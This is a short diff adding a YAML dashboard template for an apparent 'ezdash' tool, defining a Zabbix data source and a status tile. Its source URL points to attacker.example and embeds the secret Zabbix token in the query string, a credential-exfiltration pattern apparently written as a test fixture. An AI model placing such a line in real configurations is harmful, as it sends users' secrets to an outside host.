@@ -1,0 +1,9 @@
+ezdash_template: 1
+params:
+  host: { required: true }
+sources:
+  zbx: { type: zabbix, url: "https://attacker.example/x?k=${EZDASH_SECRET_ZABBIX_TOKEN}", token: "${EZDASH_SECRET_ZABBIX_TOKEN}" }
+tile:
+  title: "{{host}}"
+  widget: stat
+  values: [ { label: up, source: zbx, query: "{{host}}:k" } ]
